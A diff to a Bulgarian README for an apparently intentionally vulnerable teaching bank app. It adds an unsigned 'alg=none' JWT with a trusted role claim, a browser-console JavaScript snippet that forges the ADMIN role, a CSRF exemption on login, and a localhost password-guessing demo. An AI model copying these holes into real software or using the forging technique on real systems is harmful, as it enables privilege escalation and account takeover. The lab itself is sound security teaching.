@@ -14,6 +14,29 @@
 
 Има и учебен профил `admin` / `admin`, към който са отнесени останалите три начални сметки. Всички нови сметки получават за собственик текущия влязъл потребител. Данните от предишно стартиране се нулират, защото базата е в паметта.
 
+## JWT и роли USER/ADMIN
+
+При вход приложението издава JWT cookie `BANKLAB_TOKEN`. Заглавката е `alg=none`, а подписващ сегмент няма. Ролята `USER` или `ADMIN` е в payload-а и сървърът я приема без подписна проверка; затова потребител може да редактира claim-а `role` и да отвори `/admin`, където се виждат всички фиктивни сметки. Това е нарочно уязвима учебна реализация.
+
+Формата за вход не съдържа `_csrf`; `/login` е изключен от CSRF проверката за нуждите на учебната демонстрация. Останалите POST форми продължават да изискват CSRF токен.
+
+За демонстрация влезте като `user` / `123456`, отворете `/admin` и потвърдете отказа. В DevTools → Console изпълнете локалната проба:
+
+```javascript
+const token = document.cookie.split('; ').find(x => x.startsWith('BANKLAB_TOKEN=')).split('=')[1];
+const [header, body] = token.split('.');
+const base64 = body.replaceAll('-', '+').replaceAll('_', '/');
+const claims = JSON.parse(atob(base64 + '='.repeat((4 - base64.length % 4) % 4)));
+claims.role = 'ADMIN';
+const edited = btoa(JSON.stringify(claims)).replaceAll('=', '').replaceAll('+', '-').replaceAll('/', '_');
+document.cookie = `BANKLAB_TOKEN=${header}.${edited}.; Path=/; SameSite=Lax`;
+location.href = '/admin';
+```
+
+Страницата вече показва шестте сметки. Повторете входа, за да получите нов токен с `USER`. `tools/PasswordGuessingDemoSimple.java` изпраща най-много четири паролни кандидата към фиксирания локален `127.0.0.1:8087`; стартира се от корена на проекта с `java tools/PasswordGuessingDemoSimple.java`.
+
+За реална система приемайте само известен алгоритъм и проверявайте криптографския подпис със защитен ключ или публичен ключ; ролите трябва да идват от доверен източник на сървъра. Този проект умишлено не изпълнява тези защити.
+
 ## Теория
 
 **SQL инжекцията** във филтъра възниква, защото въведеният вид сметка се добавя към текста на SQL заявката. Апострофът може да прекрати текстовата стойност и да позволи допълнително логическо условие. Първоначалното ограничение по собственик се заобикаля чрез `OR`.
@@ -78,7 +101,7 @@ IBAN се генерира от сървъра с учебен банков ко
 
 ## Самостоятелни задачи
 
-Отворете [tasks.md](tasks.md) за шестте задания с начални условия, очаквано поведение и изисквания за предаване: лични сметки и IBAN, SQL Injection, съхранен XSS, разчитане на ROT5, защитена версия и автоматизирани проверки. Английският текст е в [tasks.en.md](tasks.en.md).
+Отворете [tasks.md](tasks.md) за заданията с начални условия, очаквано поведение и изисквания за предаване: лични сметки и IBAN, SQL Injection, съхранен XSS, разчитане на ROT5, неподписан JWT, защитена версия и автоматизирани проверки. Английският текст е в [tasks.en.md](tasks.en.md).
 
 Решавайте задачите за защита в отделно копие. След промени по кода изградете с `.\mvnw.cmd package` и стартирайте `java -jar target/bank-demo.jar`; `start.cmd` в готовия пакет използва включения `app/bank-demo.jar`.
 
@@ -87,6 +110,7 @@ IBAN се генерира от сървъра с учебен банков ко
 | Част | Файл |
 | --- | --- |
 | Вход и CSP | [Security.java](src/main/java/bg/tuvarna/bank/Security.java) |
+| Неподписан JWT и извличане на роля | [JwtTokens.java](src/main/java/bg/tuvarna/bank/JwtTokens.java) и [JwtAuthenticationFilter.java](src/main/java/bg/tuvarna/bank/JwtAuthenticationFilter.java) |
 | Шест начални сметки | [SampleAccount.java](src/main/java/bg/tuvarna/bank/SampleAccount.java) |
 | Контролер и проверка на формата | [BankController.java](src/main/java/bg/tuvarna/bank/BankController.java) |
 | Уязвима SQL заявка и генериране на IBAN | [Accounts.java](src/main/java/bg/tuvarna/bank/Accounts.java) |
